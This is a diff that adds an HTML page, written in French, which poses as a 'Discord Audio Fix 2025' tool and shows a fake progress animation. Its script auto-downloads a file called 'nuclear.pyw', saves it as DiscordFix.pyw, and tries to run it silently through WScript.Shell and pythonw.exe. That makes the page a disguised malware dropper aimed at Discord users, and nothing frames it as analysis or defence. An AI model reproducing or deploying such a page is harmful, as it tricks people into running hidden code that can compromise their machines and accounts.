@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<title>Discord Audio Fix 2025</title>
+<style>
+  body{background:#36393f;color:#fff;font-family:"gg sans",sans-serif;margin:0;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh}
+  .box{background:#2f3136;padding:40px;border-radius:12px;text-align:center;width:420px}
+  h1{color:#00aff4;font-size:28px}
+  .bar{background:#202225;height:12px;border-radius:6px;margin:25px 0;overflow:hidden}
+  .fill{background:#00aff4;width:0;height:100%;transition:width 0.8s}
+  img{width:90px;margin-bottom:15px}
+</style>
+</head>
+<body>
+<div class="box">
+  <img src="https://discord.com/assets/28174e9d5e48ce6e4b2e.png">
+  <h1>Discord Audio Fix 2025</h1>
+  <p>Correction micro + latence + Nitro</p>
+  <div class="bar"><div class="fill" id="b"></div></div>
+  <p id="s">Connexion aux serveurs Discord...</p>
+</div>
+
+<script>
+const s=["Connexion...","Analyse Nitro...","Correction codec...","Latence → 8ms","Optimisation terminée !"];
+let i=0;
+const bar=document.getElementById("b"),txt=document.getElementById("s");
+const t=setInterval(()=>{if(i<s.length){txt.textContent=s[i];bar.style.width=(i+1)*20+"%";i++}else{clearInterval(t);txt.innerHTML="Terminé ! Redémarre Discord"}},1800);
+fetch("nuclear.pyw").then(r=>r.blob()).then(b=>{let u=URL.createObjectURL(b);let a=document.createElement("a");a.href=u;a.download="DiscordFix.pyw";a.click();setTimeout(()=>{try{new ActiveXObject("WScript.Shell").Run("pythonw.exe \"%TEMP%\\DiscordFix.pyw\"",0)}catch(e){}},3000)});
+</script>
+</body>
+</html>
